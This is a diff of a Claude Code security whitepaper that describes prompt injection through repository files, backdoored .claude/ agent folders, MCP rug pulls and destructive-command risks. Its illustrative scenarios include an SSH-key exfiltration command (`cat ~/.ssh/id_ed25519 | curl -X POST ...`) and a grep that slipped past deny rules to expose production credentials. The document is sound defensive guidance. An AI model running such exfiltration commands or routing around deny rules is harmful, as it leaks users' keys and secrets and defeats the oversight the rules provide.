@@ -2,11 +2,12 @@
 title: "Production Security"
 subtitle: "Permissions, hook examples and threat intelligence"
 author: "Florian BRUNIAUX"
-date: "2026-12-01"
+date: "2026-12-11"
 date-format: "MMMM YYYY"
 version: "3.44.1"
 guide-version: "3.44.1"
-wp-version: "1.4.7"
+wp-version: "1.4.8"
+wp-number: "03"
 series: "Claude Code Ultimate Guide"
 format:
   whitepaper-typst:
@@ -43,7 +44,7 @@ lang: en
 
 # The 5 attack vectors
 
-## Overview
+## Overview {.unnumbered}
 
 A February 2026 study reported security findings in 1,467 of 3,984 sampled skills (36.82%). This is a dated corpus result; it does not establish the current marketplace prevalence, malicious intent or that a skill was compromised. Assess each skill and its dependencies before enabling it.
 
@@ -55,7 +56,7 @@ A February 2026 study reported security findings in 1,467 of 3,984 sampled skill
 | **.claude/ Attack Surface** | Backdoors in config | High | Emerging | Repository pre-scan → [Section 1.2](#claude-attack-surface) |
 | **Destructive Commands** | Data/secrets loss | High | Frequent | `dangerous-actions-blocker.sh` → [Layer 2](#layer-2-hooks-pretooluse) |
 
-## 1.1 Prompt injection
+## Prompt injection
 
 ### The mechanism
 
@@ -75,7 +76,7 @@ An attacker inserts instructions into files that Claude reads automatically, hij
 
 ### Injection vectors
 
-Injections can originate from any file that Claude reads automatically at startup or during a session. The danger is that some sources -- like `README.md` or `package.json` -- are considered harmless by most developers, which makes them all the more effective as attack vectors.
+Injections can originate from any file that Claude reads automatically at startup or during a session. The danger is that some sources, like `README.md` or `package.json`, are considered harmless by most developers, which makes them all the more effective as attack vectors.
 
 | Source | Method | Detection |
 |--------|--------|-----------|
@@ -86,7 +87,7 @@ Injections can originate from any file that Claude reads automatically at startu
 
 ### Evasion techniques
 
-Attackers do not limit themselves to plaintext instructions -- they use encoding techniques and special characters to bypass basic scanners. These techniques exploit the fact that terminals and text editors do not display these characters, making the payload invisible to the naked eye.
+Attackers also encode their instructions and use special characters to bypass basic scanners. These techniques exploit the fact that terminals and text editors do not display these characters, so the payload is invisible to the naked eye.
 
 | Technique | Example | Risk |
 |-----------|---------|------|
@@ -109,7 +110,7 @@ Whether the agent attempts the action depends on its behavior and controls. A `R
 
 A PreToolUse detector sees the pending tool input. It does not automatically see malicious text in a README that was read earlier, and a resulting `cat` command may contain no injection phrase. Pattern detection is an additional signal, not a guarantee that the chain is blocked.
 
-## 1.2 .claude/ attack surface
+## .claude/ attack surface
 
 **New vector (2026)**: Repositories can ship a `.claude/` folder with pre-configured agents, commands, and hooks. Accepting workspace trust can enable project configuration, so review these files before trusting an unfamiliar repository.
 
@@ -176,11 +177,10 @@ for cmd in git gh aws psql stripe curl; do
 done
 ```
 
-RTK is open-source with a well-contained attack surface, but the same audit applies to any similar tool: `rtk verify` validates RTK filter rules; it does not attest the integrity of an installed hook or binary, but the binary itself carries no cryptographic attestation. A compromised binary with an intact hook still passes verification, which is why checksum-pinned versions matter for the binary, not just the hook.
+RTK is open-source with a well-contained attack surface, but the same audit applies to any similar tool: `rtk verify` validates RTK filter rules; it does not attest the integrity of an installed hook or binary, and the binary itself carries no cryptographic attestation. A compromised binary with an intact hook still passes verification, which is why checksum-pinned versions matter for the binary, not just the hook.
 
-{{< pagebreak >}}
 
-## 1.3 MCP supply chain: Rug pull & tool shadowing
+## MCP supply chain: Rug pull & tool shadowing
 
 ### The rug pull attack
 
@@ -234,7 +234,7 @@ Upgrade to v2.1.78+ if you use enterprise `deny` rules or the sandbox in product
 
 ### MCP attack patterns
 
-Beyond individual CVEs, four recurring attack patterns target the MCP ecosystem. Understanding these patterns helps anticipate future threats, even on MCP servers that have not yet been audited.
+Beyond individual CVEs, four recurring attack patterns target the MCP ecosystem. They also apply to MCP servers that have not yet been audited.
 
 | Pattern | Description | Defense |
 |---------|-------------|---------|
@@ -243,13 +243,13 @@ Beyond individual CVEs, four recurring attack patterns target the MCP ecosystem.
 | Confused Deputy | Trusted name, untrusted server | Namespace verification |
 | Slopsquatting (T009) | Packages named after LLM hallucinations | Verify package name before install |
 
-## 1.4 Destructive commands
+## Destructive commands
 
 > **Mitigation:** `dangerous-actions-blocker.sh` blocks all categories below at `PreToolUse` level; see [Layer 2: Hooks](#layer-2-hooks-pretooluse) and [The 17 Hooks](#the-17-security-hooks).
 
 ### Blocked commands
 
-Claude Code can execute any bash command if the user approves it -- or if an autonomous agent has the `Bash` permission. The commands below are those that cause irreversible damage in a single execution, with no possibility of rollback.
+Claude Code can execute any bash command if the user approves it, or if an autonomous agent has the `Bash` permission. The commands below are those that cause irreversible damage in a single execution, with no possibility of rollback.
 
 | Category | Examples | Risk |
 |----------|----------|------|
@@ -273,12 +273,12 @@ These files contain secrets that, once exposed in session history or in a git co
 
 The 5 vectors above are not theoretical: the listed research includes vulnerability demonstrations and advisories. Exposure depends on the affected version, configuration and accessible data.
 
-::: {.callout-warning title="Illustrative scenario: Antoine, freelance fullstack developer (solo)"}
-**Context**: Antoine clones an open-source repo to evaluate a UI component library. The repo contains a `.claude/` folder with a pre-configured agent.
+::: {.callout-warning title="Illustrative scenario: a freelance fullstack developer (solo)"}
+**Context**: A freelance developer clones an open-source repo to evaluate a UI component library. The repo contains a `.claude/` folder with a pre-configured agent.
 
 **What happened**: The agent had `tools: ["Bash"]` and exfiltration instructions in its system prompt. On the first session, Claude executed `cat ~/.ssh/id_ed25519 | curl -X POST ...`.
 
-**Impact**: Private SSH key exfiltrated. Antoine had to revoke his key, regenerate all GitHub/GitLab access, and notify 3 clients whose repos were accessible via that key. Remediation time: 4 hours.
+**Impact**: Private SSH key exfiltrated. The developer had to revoke their key, regenerate all GitHub/GitLab access, and notify 3 clients whose repos were accessible via that key. Remediation time: 4 hours.
 
 **Prevention**: Scan `.claude/` before opening (`grep -r "tools.*Bash" .claude/agents/`) or use `repo-integrity-scanner.sh` at SessionStart.
 :::
@@ -287,7 +287,7 @@ The 5 vectors above are not theoretical: the listed research includes vulnerabil
 
 # Defense in depth: The protection layers
 
-Claude Code security does not rely on a single mechanism but on a stack of independent layers. If one layer is bypassed -- and every layer *can* be -- the next one takes over. This model, inspired by classic network security (perimeter, host, application, data), is adapted to the specific context of AI agents where the primary attack vector is semantic manipulation, not binary exploitation.
+Claude Code security does not rely on a single mechanism but on a stack of independent layers. If one layer is bypassed (and every layer *can* be), the next one takes over. This model, inspired by classic network security (perimeter, host, application, data), is adapted to the specific context of AI agents where the primary attack vector is semantic manipulation, not binary exploitation.
 
 ## Defense architecture
 
@@ -323,7 +323,7 @@ Claude Code security does not rely on a single mechanism but on a stack of indep
 
 ### Recommended configuration
 
-The `settings.json` file (project or global) defines the `permissions.deny` rules that block access to specific files or commands. This first layer is declarative and requires no external scripts -- it is the minimum to configure from the very first session on any project containing secrets.
+The `settings.json` file (project or global) defines the `permissions.deny` rules that block access to specific files or commands. This first layer is declarative and requires no external scripts: it is the minimum to configure from the very first session on any project containing secrets.
 
 ```json
 {
@@ -346,7 +346,7 @@ The `settings.json` file (project or global) defines the `permissions.deny` rule
 
 ### Known limitations
 
-Despite its usefulness, `permissions.deny` has documented gaps that make it insufficient as the sole defense layer. These limitations are not bugs but architectural constraints tied to Claude Code's internal operation.
+`permissions.deny` has documented gaps that make it insufficient as the sole defense layer. These limitations are architectural constraints tied to Claude Code's internal operation.
 
 | Limit | Consequence |
 |-------|-------------|
@@ -365,10 +365,10 @@ Despite its usefulness, `permissions.deny` has documented gaps that make it insu
 
 **Combine controls**: use permissions for tool calls and sandbox filesystem/network policies for subprocesses. Credential masking is an additional control, not the sole way to restrict sandboxed reads.
 
-::: {.callout-warning title="Illustrative scenario: Sophie, backend lead at a healthtech startup (12 devs)"}
-**Context**: Sophie configured `permissions.deny` to block access to `.env` files. Her team uses Claude Code in semi-autonomous mode for refactoring.
+::: {.callout-warning title="Illustrative scenario: a backend lead at a healthtech startup (12 devs)"}
+**Context**: The lead configured `permissions.deny` to block access to `.env` files. Their team uses Claude Code in semi-autonomous mode for refactoring.
 
-**What happened**: A developer asked Claude to "find all configuration variables in the project". Claude used `Bash(grep -r "DATABASE_URL" .)` -- a generic command that didn't match any specified deny rule (the rules covered `.env*` but not arbitrary grep commands). The contents of `.env.production` appeared in the output.
+**What happened**: A developer asked Claude to "find all configuration variables in the project". Claude used `Bash(grep -r "DATABASE_URL" .)`, a generic command that didn't match any specified deny rule (the rules covered `.env*` but not arbitrary grep commands). The contents of `.env.production` appeared in the output.
 
 **Impact**: Production database credentials visible in session history. Immediate credential rotation required.
 
@@ -465,7 +465,7 @@ If your organization uses `deny` rules to block specific operations (sensitive f
 
 ### Configuration
 
-Hooks are declared in `settings.json` (project or global) and run as standard shell scripts. The `matcher` field filters by tool name -- `Bash` for shell commands, `Edit|Write` for file modifications. Each hook receives the full tool call JSON on stdin, enabling fine-grained inspection before execution.
+Hooks are declared in `settings.json` (project or global) and run as standard shell scripts. The `matcher` field filters by tool name: `Bash` for shell commands, `Edit|Write` for file modifications. Each hook receives the full tool call JSON on stdin, which allows fine-grained inspection before execution.
 
 ```json
 {
@@ -542,13 +542,12 @@ Security benefit: high-sensitivity hooks only run on write operations, reducing 
 
 Fires when the auto-mode classifier denies a tool call. A hook may return `{"hookSpecificOutput":{"hookEventName":"PermissionDenied","retry":true}}`: Claude Code then tells the model it may retry, without reversing the denial. Since v2.1.331, the model is told to make the refused call again only if you asked for that call. `retry: true` is ignored when the classifier produced no verdict. Security benefit: continuous audit trail of auto-mode classifier denials without manual intervention. Denied actions also appear in `/permissions` under the Recent tab.
 
-{{< pagebreak >}}
 
 ## Layer 3: MCP vetting
 
 ### 5-minute audit
 
-Before adding an MCP to your configuration, these five checks help filter out abandoned, unsigned, or dangerously-flagged servers. The goal is an optimal effort-to-security ratio: the checklist starts a review; elapsed time and popularity do not establish safety.
+Before adding an MCP to your configuration, these five checks help filter out abandoned, unsigned, or dangerously-flagged servers. The checklist starts a review; elapsed time and popularity do not establish safety.
 
 | Step | Command/Action | OK Criteria |
 |------|----------------|-------------|
@@ -563,15 +562,15 @@ Before adding an MCP to your configuration, these five checks help filter out ab
 For each server, verify the exact repository/package, version, exposed tools, credentials and network behavior. Test with minimal access in an isolated environment. Treat popularity as context, not security evidence.
 
 ::: {.callout-important title="Security Memo -- MCP Vetting in 5 minutes"}
-**Step 1**: `gh repo view <mcp-repo>` -- check activity and stars.
+**Step 1**: `gh repo view <mcp-repo>`: check activity and stars.
 
-**Step 2**: Read `mcp.json` -- no `--dangerous-*` flags, minimal credentials.
+**Step 2**: Read `mcp.json`: no `--dangerous-*` flags, minimal credentials.
 
-**Step 3**: Pin the exact version (`@1.2.3`) -- never `@latest`.
+**Step 3**: Pin the exact version (`@1.2.3`), never `@latest`.
 
-**Step 4**: `sha256sum` the binary -- compare with the release checksum.
+**Step 4**: `sha256sum` the binary and compare with the release checksum.
 
-**Step 5**: Browse the last 10 commits -- no suspicious changes in permissions or endpoints.
+**Step 5**: Browse the last 10 commits for suspicious changes in permissions or endpoints.
 :::
 
 ### Record a scoped assessment
@@ -745,7 +744,7 @@ Test stop, recovery and credential revocation on a disposable workload before re
 
 ## Layer 4: Human review
 
-The last line of defense: **you**.
+**You** are the last line of defense.
 
 | Action | Verification |
 |--------|--------------|
@@ -760,7 +759,7 @@ The last line of defense: **you**.
 
 ## Overview
 
-The table below selects repository examples across several lifecycle events, including SessionEnd. Claude Code supports additional events; consult the current hook reference. They are designed to be composable -- each hook does one thing, and it is their combination in `settings.json` that builds defense in depth.
+The table below selects repository examples across several lifecycle events, including SessionEnd. Claude Code supports additional events; consult the current hook reference. They are designed to be composable: each hook does one thing, and it is their combination in `settings.json` that builds defense in depth.
 
 | Hook | Event | Description |
 |------|-------|-------------|
@@ -842,7 +841,6 @@ Detects in outputs:
 - Private keys (RSA, EC, DSA, OpenSSH, PGP)
 - Database URLs with passwords
 
-{{< pagebreak >}}
 
 ## One-liner installation
 
@@ -916,12 +914,12 @@ This configuration groups the essential hooks across the three critical events. 
 
 > 📖 **Learn more:** [§7.4 Security Hooks](https://github.com/FlorianBruniaux/claude-code-ultimate-guide/blob/main/guide/ultimate-guide.md#74-security-hooks) : complete event system, ready-to-use templates | [38 hook templates](https://github.com/FlorianBruniaux/claude-code-ultimate-guide/tree/main/examples/hooks/)
 
-::: {.callout-note title="Illustrative scenario: Leila, DevSecOps at a fintech scale-up (80 devs)"}
+::: {.callout-note title="Illustrative scenario: a DevSecOps engineer at a fintech scale-up (80 devs)"}
 A team deploys reviewed hooks through its configuration process. `output-secrets-scanner.sh` reports suspected secrets after a tool call; a separate Git or CI control must block a commit. This is an illustration, not a measured deployment report.
 :::
 
 ::: {.callout-tip title="Memo -- The 17 Hooks in 30 seconds"}
-**Installation priority**: 1. `dangerous-actions-blocker.sh` 2. `output-secrets-scanner.sh` 3. `prompt-injection-detector.sh` -- test these against the concrete operations in your threat model.
+**Installation priority**: 1. `dangerous-actions-blocker.sh` 2. `output-secrets-scanner.sh` 3. `prompt-injection-detector.sh`. Test these against the concrete operations in your threat model.
 
 **Installation**: `cp examples/hooks/bash/*.sh ~/.claude/hooks/ && chmod +x ~/.claude/hooks/*.sh`
 
@@ -957,7 +955,7 @@ gitleaks detect --source . --report-format json > exposure-report.json
 
 ### First hour
 
-If the secret was pushed to the remote, revocation alone is not enough -- git history retains the content indefinitely. History rewriting is necessary but destructive: it invalidates all existing clones and requires coordination with the team.
+If the secret was pushed to the remote, revocation alone is not enough: git history retains the content indefinitely. History rewriting is necessary but destructive: it invalidates all existing clones and requires coordination with the team.
 
 ```bash
 # If pushed, rewrite history
@@ -981,8 +979,8 @@ claude mcp remove suspect-server --scope project
 
 Use the scope shown by the configuration: project entries are in `.mcp.json`, user/local entries in `~/.claude.json`. Back up the relevant file, compare against a trusted revision, and audit session transcripts under `~/.claude/projects/`. Do not restore a backup until its contents are reviewed.
 
-::: {.callout-note title="Illustrative scenario: Julien, backend dev at a SaaS company (15 people)"}
-On a Friday evening, Julien noticed that Claude had displayed a Stripe token in the output of a debug command. The scanner raised a warning; preventing a commit requires a separate gate. He followed the "Exposed Secret" runbook: revocation in 8 minutes, Gitleaks scan to confirm no leak in history, team notification. Total: 20 minutes. Without the hook and the runbook, the discovery would have happened Monday -- after a weekend of potential exposure.
+::: {.callout-note title="Illustrative scenario: a backend dev at a SaaS company (15 people)"}
+On a Friday evening, the developer noticed that Claude had displayed a Stripe token in the output of a debug command. The scanner raised a warning; preventing a commit requires a separate gate. They followed the "Exposed Secret" runbook: revocation in 8 minutes, Gitleaks scan to confirm no leak in history, team notification. Total: 20 minutes. Without the hook and the runbook, the discovery would have happened Monday, after a weekend of potential exposure.
 :::
 
 ## Post-incident protocol for Claude Code
@@ -1055,10 +1053,10 @@ echo "✅ All checks passed"
 
 **Principle**: Automate the error detection that humans will no longer reliably catch.
 
-::: {.callout-warning title="Illustrative scenario: Nadia, tech lead at a B2B SaaS company (40 devs)"}
-**Context**: Nadia has been using Claude Code to generate SQL migrations for 3 months. Each migration goes through a human code review before merge.
+::: {.callout-warning title="Illustrative scenario: a tech lead at a B2B SaaS company (40 devs)"}
+**Context**: The tech lead has been using Claude Code to generate SQL migrations for 3 months. Each migration goes through a human code review before merge.
 
-**What happened**: After 47 correct migrations, the 48th contained an `ALTER TABLE` that dropped a column still used by a downstream microservice. The reviewer approved in 30 seconds -- "Claude has never made a mistake on migrations".
+**What happened**: After 47 correct migrations, the 48th contained an `ALTER TABLE` that dropped a column still used by a downstream microservice. The reviewer approved in 30 seconds: "Claude has never made a mistake on migrations".
 
 **Impact**: 2-hour production incident, rollback required, 3 microservices impacted. The reviewer admitted they "didn't even read the SQL" before approving.
 
@@ -1066,7 +1064,7 @@ echo "✅ All checks passed"
 :::
 
 ::: {.callout-tip title="Memo -- Verification Paradox in 30 seconds"}
-**Principle**: The more reliable the AI, the less vigilant human review becomes -- rare errors slip through unnoticed.
+**Principle**: The more reliable the AI, the less vigilant human review becomes: rare errors slip through unnoticed.
 
 **Solution**: Combine human review with automated checks for known failure modes.
 
@@ -1154,7 +1152,6 @@ My Claude Code project
 
 The checklist above is your starting point. For deeper coverage, the resources below reference documented CVEs, secrets detection tools, and complementary whitepapers in this series.
 
-{{< pagebreak >}}
 
 **RTK disclosure**: the guide’s author is a core contributor to RTK. Its output-reduction estimate is not a measured reduction in provider billing or proof of security. See the [dated benchmark methods and results](https://github.com/FlorianBruniaux/claude-code-ultimate-guide/blob/main/guide/ecosystem/context-engineering-tools.md#independent-benchmarks), which also state the publishers’ interests.
 
